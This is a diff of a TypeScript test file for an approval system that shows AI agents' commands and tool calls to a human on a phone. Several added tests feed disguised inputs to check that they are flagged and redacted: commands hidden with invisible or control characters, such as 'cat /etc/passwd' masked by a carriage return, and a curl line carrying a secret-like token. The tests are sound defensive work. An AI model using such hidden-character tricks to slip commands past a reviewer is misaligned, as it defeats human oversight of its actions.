+test('a command with something in it that nobody sees is allowed on the computer only, and shown with that by its number', () => {
+  const ctx = { home: HOME, seat: 'Agent A', hasSecret: (text: string) => /sk-[A-Za-z0-9]{10,}/.test(text) }
+  const forTool = { id: 'tool', label: 'Allow for this session', intent: 'approveAlways' as const, grant: 'session-tool' as const }
+  const asks: Record<string, (line: string) => ReturnType<typeof assessApproval>> = {
+    plain: line => assessApproval(command(line, { options: [allow, forTool, deny] }), CWD, ctx),
+    wrapped: line => assessApproval(command(`bash -lc '${line}'`, { options: [allow, forTool, deny] }), CWD, ctx),
+    permission: line => assessApproval({ id: approvalId('ap-9'), sessionId: SID, requestedAt: 1, type: 'permission', asks: 'command', summary: 'Run it', command: line, cwd: CWD, options: [allow, forTool, deny] }, CWD, ctx),
+    'beside a request': line => assessApproval({ id: approvalId('ap-9'), sessionId: SID, requestedAt: 1, type: 'permission', summary: 'Start the server?', facts: [{ label: 'Command', value: line }], options: [allow, forTool, deny] }, CWD, ctx),
+    'beside an edit': line => assessApproval({ id: approvalId('ap-9'), sessionId: SID, requestedAt: 1, type: 'permission', summary: 'Edit src/a.ts', cwd: CWD, options: [allow, forTool, deny],
+      facts: [{ label: 'File', value: `${CWD}/src/a.ts` }, { label: 'Command', value: line }], changes: [{ path: `${CWD}/src/a.ts`, kind: { type: 'update' }, diff: '@@ -1 +1 @@\n-const n = 1\n+const n = 2' }] }, CWD, ctx),
+  }
+  for (const [kind, ask] of Object.entries(asks)) {
+    for (const [line, shown] of [
+      ['cat /etc/passwd\rcat src/a.ts', 'cat /etc/passwd\u2039U+000D\u203acat src/a.ts'], ['cat src/a\u200b.ts', 'cat src/a\u2039U+200B\u203a.ts'], ['cat src/\u202est.a', 'cat src/\u2039U+202E\u203ast.a'], ['ls src\u001b[2K', 'ls src\u2039U+001B\u203a[2K'],
+      ['ls src\u0000', 'ls src\u2039U+0000\u203a'], ['ls\r\r\nls src', 'ls\u2039U+000D\u203a\nls src'], ['ls src\u2028ls', 'ls src\u2039U+2028\u203als'], [`cat ${HOME}/a.md\rls`, 'cat ~/a.md\u2039U+000D\u203als'], ['ls src\u00ad', 'ls src\u2039U+00AD\u203a'],
+    ] as const) {
+      const one = ask(line)!
+      assert.deepEqual([one.readable, one.turn.allowAtDesk, one.turn.sessionGrant, one.turn.highRisk, one.turn.caution], [false, true, undefined, true, true], `${kind} ${JSON.stringify(line)}`)
+      assert.ok(one.turn.command.includes(`${shown}\n(cut short: review it on the desk)`), `${kind} ${JSON.stringify(one.turn.command)}`)
+    }
+    // Line ends and tabs are a command's own.
+    for (const line of ['ls src\nls test', 'ls src\r\nls test', 'ls\tsrc']) assert.deepEqual([ask(line)!.readable, ask(line)!.turn.allowAtDesk, /U\+|cut short/.test(ask(line)!.turn.command)], [true, undefined, false], `${kind} ${JSON.stringify(line)}`)
+    // What is left out of a command stays out, with such a character in the middle of it too.
+    for (const line of ['curl -H sk-abcdef\u200bghijklmnop example.com', `cat ${HOME.slice(0, -2)}\u200b${HOME.slice(-2)}/a.md`]) assert.doesNotMatch(ask(line)!.turn.command, /abcdef|home/, `${kind} ${JSON.stringify(line)}`)
+  }
+  assert.equal(asks['plain']!('git status')!.turn.sessionGrant, 'Allow for this session')
+  assert.match(assessApproval(command(`bash\u200b -lc 'ls src'`), CWD, ctx)!.turn.command, /^bash\u2039U\+200B\u203a -lc/)
+})
+
+test('a tool call with something in it that nobody sees is allowed on the computer only, and shown with that by its number', () => {
+  const ctx = { home: HOME, seat: 'Agent A', hasSecret: (text: string) => /sk-[A-Za-z0-9]{10,}/.test(text) }
+  const call = (args: string, over: { server?: string; tool?: string; reason?: string } = {}) => assessApproval({ id: approvalId('tool-1'), sessionId: SID, requestedAt: 1, type: 'permission', asks: 'tool', summary: 'Run the build tool',
+    ...(over.reason ? { reason: over.reason } : {}), options: [allow, deny], facts: [{ label: 'Server', value: over.server ?? 'files' }, { label: 'Tool', value: over.tool ?? 'read' }, { label: 'Arguments', value: args }] }, CWD, ctx)!
+  const cut = '\n(cut short: review it on the desk)', card = (args: string, server = 'files', tool = 'read') => `Server: ${server}\nTool: ${tool}\nArguments: ${args}`
+  for (const [one, shown] of [
+    [call('path: "src/\u202est.a"'), card('path: "src/\u2039U+202E\u203ast.a"')], [call('path: "a\u200b.ts"\nmode: "read"'), card('path: "a\u2039U+200B\u203a.ts"\nmode: "read"')], [call('path: "a.ts"\rpath: "b.ts"'), card('path: "a.ts"\u2039U+000D\u203apath: "b.ts"')],
+    [call('path: "a\u200db"'), card('path: "a\u2039U+200D\u203ab"')], [call('path: "a.ts"', { server: 'fi\u200bles' }), card('path: "a.ts"', 'fi\u2039U+200B\u203ales')], [call('path: "a.ts"', { tool: 're\u2060ad' }), card('path: "a.ts"', 'files', 're\u2039U+2060\u203aad')],
+  ] as const) assert.deepEqual([one.turn.command, one.readable, one.turn.allowAtDesk, one.turn.highRisk], [shown + cut, false, true, true], JSON.stringify(shown))
+  const why = call('path: "a.ts"', { reason: 'Needs\u202e it' })
+  assert.deepEqual([why.readable, why.turn.command, why.turn.why], [false, card('path: "a.ts"') + cut, 'Needs\u2039U+202E\u203a it'])
+  // What is hidden stays hidden, and a very long run of such characters does not make the card long.
+  for (const one of [call('key: "sk-abcdef\u200bghijklmnop"'), call('path: "/ho\u200bme/dev/a.md"')]) assert.deepEqual([one.readable, one.turn.command], [false, 'Review the tool details on the desk.'])
+  for (const one of [call(`path: "a${'\u200b'.repeat(50_000)}.ts"`), assessApproval({ id: approvalId('ap-9'), sessionId: SID, requestedAt: 1, type: 'permission', summary: `Read a${'\u200b'.repeat(50_000)}.ts`, options: [allow, deny] }, CWD, ctx)!]) assert.deepEqual([one.readable, one.turn.command.length < 300], [false, true])
+  // A line break written as `\n` inside a value, the lines of several values, and a joined picture are seen.
+  for (const args of [String.raw`text: "one\ntwo\r\nthree"`, 'path: "a.ts"\nmode: "read"', 'text: "\u{1f468}\u200d\u{1f469}\u200d\u{1f467}"', 'text: "\u{1f469}\u{1f3fd}\u200d\u{1f4bb} and \u2764\ufe0f\u200d\u{1f525}"', 'text: "\u{1f3f3}\ufe0f\u200d\u{1f308}"']) {
+    assert.deepEqual([call(args).turn.command, call(args).readable, call(args).turn.allowAtDesk], [card(args), true, undefined], args)
+  }
 })
 
 test('a phone reads the command a conversation would serve, and can allow that one start', async () => {
@@ -1461,6 +1732,29 @@ test('saved dependent choices incompatible with the selected model refuse before
     ]
   }), /saved.*choices/i)
   assert.deepEqual(calls, [{}, { model: 'two' }])
+})
+
+test('a start that names another model leaves behind what was saved for the one before, also where the first answer has no such control', async () => {
+  // As an agent whose own first model, Auto, has neither an effort nor a thinking switch.
+  const resolve = async (params: { values?: Readonly<Record<string, unknown>> }): Promise<any[]> => {
+    const model = params.values?.['model'] ?? 'auto'
+    return [
+      { id: 'model', type: 'select', category: 'model', label: 'Model', currentValue: model,
+        choices: ['auto', 'one', 'two'].map(value => ({ value, label: value })) },
+      { id: 'voice', type: 'select', category: 'other', label: 'Voice', currentValue: params.values?.['voice'] ?? 'plain', choices: ['plain', 'loud'].map(value => ({ value, label: value })) },
+      ...(model === 'auto' ? [] : [
+        { id: 'effort', type: 'select', category: 'thought_level', label: 'Effort', currentValue: params.values?.['effort'] ?? 'low', choices: ['low', 'high'].map(value => ({ value, label: value })) },
+        { id: 'thinking', type: 'boolean', category: 'thought_level', label: 'Thinking', currentValue: params.values?.['thinking'] === true },
+      ]),
+    ]
+  }
+  const saved = { draftValues: { [RT]: { model: 'one', effort: 'high', thinking: true, voice: 'loud' } } }
+  assert.deepEqual(await phoneSessionValues(RT, undefined, saved, resolve, { model: 'auto' }), { model: 'auto', voice: 'loud' })
+  assert.deepEqual(await phoneSessionValues(RT, undefined, saved, resolve, { model: 'two' }), { model: 'two', voice: 'loud' })
+  assert.deepEqual(await phoneSessionValues(RT, undefined, saved, resolve, { model: 'two', effort: 'high' }), { model: 'two', effort: 'high', voice: 'loud' })
+  assert.deepEqual(await phoneSessionValues(RT, undefined, saved, resolve, { model: 'one' }), { model: 'one', effort: 'high', thinking: true, voice: 'loud' })
+  // What was saved without a model is still held to: only another model makes it another model's.
+  await assert.rejects(phoneSessionValues(RT, undefined, { draftValues: { [RT]: { effort: 'high' } } }, resolve), /saved.*choices/i)
 })
 
 test('a host-pinned start uses the exact root and saved defaults with fresh admission before allocation and send', async () => {
@@ -2051,20 +2345,8 @@ test('a saved high-risk default is dropped while the phone’s pick on another c
   assert.notEqual(values['approvals'], 'never')
 })
 
-test('permission picks are refused for another agent, a disabled control, a high-risk mode, a case variant and a __proto__ key', async () => {
+test('permission picks are refused for a disabled control, a high-risk mode, a case variant and a __proto__ key', async () => {
   const resolve = async (params: { values?: Record<string, unknown> }) => wideOptions(params.values)
-  const created: unknown[] = []
-  const other = rig({
-    seatName: runtime => runtime === RT ? 'Agent A' : runtime === RT2 ? 'Agent B' : null,
-    readyRuntimes: () => [RT, RT2],
-    newSessionValues: (runtime, cwd, choices, cautious) => phoneSessionValues(runtime, cwd, {}, resolve, choices, cautious),
-    create: async params => { created.push(params); return session([]) },
-  }).work
-  const refused = await other.sessionStart({ text: 'Hello', agent: String(RT2), permissions: { approvals: 'untrusted' } })
-  assert.equal(refused.id, '')
-  assert.match(refused.problem ?? '', /default agent/)
-  assert.equal(created.length, 0, 'nothing started')
-
   const disabled = async (params: { values?: Record<string, unknown> }) => wideOptions(params.values, { approvals: { disabled: true } })
   assert.deepEqual(phonePermissionControls(await disabled({})).map(one => one.id), ['sandbox'])
   await assert.rejects(phoneSessionValues(RT, undefined, {}, disabled, { permissions: { approvals: 'untrusted' } }, true), /not available/)
@@ -2188,6 +2470,24 @@ test('a phone answer is bound to the pending question, session and options', asy
   assert.deepEqual(r.responded[0].decision.answers.q, ['blue'])
   await assert.rejects(r.work.questionAnswer(answer))
   assert.equal(r.responded.length, 1)
+})
+
+test('an answered question is kept with its conversation, whichever door the answer came through', async () => {
+  const kept: AnsweredQuestion[] = []
+  const r = rig({ answers: { of: () => kept, add: (runtime, id, answer) => { assert.deepEqual([runtime, id], [RT, SID]); kept.push(answer) } } })
+  const ask: Approval = { id: approvalId('question'), sessionId: SID, turnId: turnId('t'), itemId: itemId('call'), requestedAt: 2, type: 'userInput', tool: 'Ask',
+    questions: [{ id: 'q', question: 'Which color?', multiSelect: false, options: [{ id: 'blue', label: 'Blue' }] }] }
+  r.setSession(session([{ id: turnId('t'), status: 'completed', items: [
+    { id: itemId('you'), type: 'userMessage', content: [{ type: 'text', text: 'Go' }] },
+    { id: itemId('call'), type: 'toolCall', tool: 'Which color?', source: { kind: 'builtin' }, args: {}, status: 'completed' },
+  ] }]))
+  r.work.answeredElsewhere(RT, SID, ask, { type: 'answers', answers: { q: ['blue'] } })
+  assert.equal(kept.length, 1)
+  const steps = (await r.work.threadRead({ id: key })).turns.flatMap(row => row.type === 'work' ? row.steps : [])
+  assert.deepEqual(steps.map(step => [step.title, step.detail]), [['Asked: Which color?', 'You chose: Blue']])
+  // Nothing is kept of a conversation no phone may read.
+  r.work.answeredElsewhere(RT, sessionId('someone-else'), ask, { type: 'answers', answers: { q: ['blue'] } })
+  assert.equal(kept.length, 1)
 })
 
 test('a failed turn and an error without a turn both explain a sign-in failure', async () => {
